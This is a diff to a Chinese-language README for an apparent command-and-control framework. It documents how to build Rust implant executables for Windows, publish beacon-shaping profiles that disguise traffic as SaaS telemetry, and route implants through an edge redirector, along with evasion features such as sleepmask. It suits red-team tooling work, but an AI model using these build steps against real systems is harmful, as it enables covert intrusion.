@@ -2135,7 +2135,7 @@ PYTHONPATH=sdk/python python -m cyberstrike events --since 0 --limit 5
 #   c.run_task("<session_id>", "linux.whoami", {}, timeout=30, raise_on_error=True)
 ```
 
-## Rust Workhorse 快速验证（Phase 1 验证 + Phase 2 第一批）
+## Rust Workhorse 快速验证（Phase 1 验证 + Phase 2 完成）
 
 ```bash
 # 工具链：Rust stable（Windows GNU target）需要带 libgcc_eh 的 MinGW-w64（如 WinLibs）；
@@ -2143,9 +2143,17 @@ PYTHONPATH=sdk/python python -m cyberstrike events --since 0 --limit 5
 cargo test --manifest-path implant/workhorse-rs/Cargo.toml --locked
 cargo build --release --manifest-path implant/workhorse-rs/Cargo.toml --locked
 
-# 通过 c2ctl 构建 Rust 载荷（当前默认仍为 go；Rust 支持 HTTP/WS/TCP/DoH/DNS 载体、代理与心跳工作时段）
+# 通过 c2ctl 构建 Rust 载荷（默认仍为 go；Rust 支持 HTTP/WS/TCP/DoH/DNS 载体、代理、心跳工作时段与塑形）
 ./bin/c2ctl build --listener <listener_id> --implant-lang rust --goos windows --goarch amd64 \
   --out rust-agent.exe --sleep 1 --jitter 10
+
+# 信标级塑形（直连 HTTP/WS）与边缘 L1（HTTP/WS）：先发布监听器活跃 Profile
+./bin/c2ctl profile publish --listener <listener_id> --id direct-sync --version 1 --file profiles/example-saas-telemetry.json
+./bin/c2ctl build --listener <listener_id> --implant-lang rust --beacon-shaping --out rust-shaped.exe
+./bin/c2ctl edge create --name edge-rs --listen 127.0.0.1:9443 --out edge-rs.json && ./bin/edge --config edge-rs.json &
+./bin/c2ctl build --listener <listener_id> --implant-lang rust --edge-url https://127.0.0.1:9443 --edge-transport http --out rust-edge.exe
+./bin/c2ctl build --listener <listener_id> --implant-lang rust --edge-url https://127.0.0.1:9443 --edge-transport ws --out rust-edge-ws.exe
+# 塑形金丝雀：Rust 支持 STAGE/COMMIT/ROLLBACK 指令与探测上报，可用 profile rollout start 自动提交/回滚
 
 # 也可 enroll 配置后用 -config 直接运行 release 产物（用于多载体联调）
 ./bin/c2ctl implant enroll --listener <listener_id> --out rust.json --sleep 1 --jitter 10
@@ -2156,7 +2164,7 @@ cargo build --release --manifest-path implant/workhorse-rs/Cargo.toml --locked
 go test ./... -count=1   # Go 服务端/构建回归仍保持
 ```
 
-> 边界：edge L1 / beacon shaping / 塑形金丝雀、Blob/OOB、PTY/Pivot/BOF/Bytecode、Ghost 与 sleepmask 仍在 Go Workhorse 或后续 Rust 阶段；Rust 暂不支持 `--ghost`/`--edge-url`/`--beacon-shaping`（会返回明确错误）。
+> 边界：Rust 已支持 edge L1 / beacon shaping（HTTP/WS）与塑形金丝雀探测；Blob/OOB、PTY/Pivot/BOF/Bytecode、Ghost 与 sleepmask 仍在 Go Workhorse 或后续 Rust 阶段，`--ghost` 会被明确拒绝；Linux 端目前仅做 `cargo check` 交叉元数据检查。
 
 ## 本地 Wine 运行环境
 
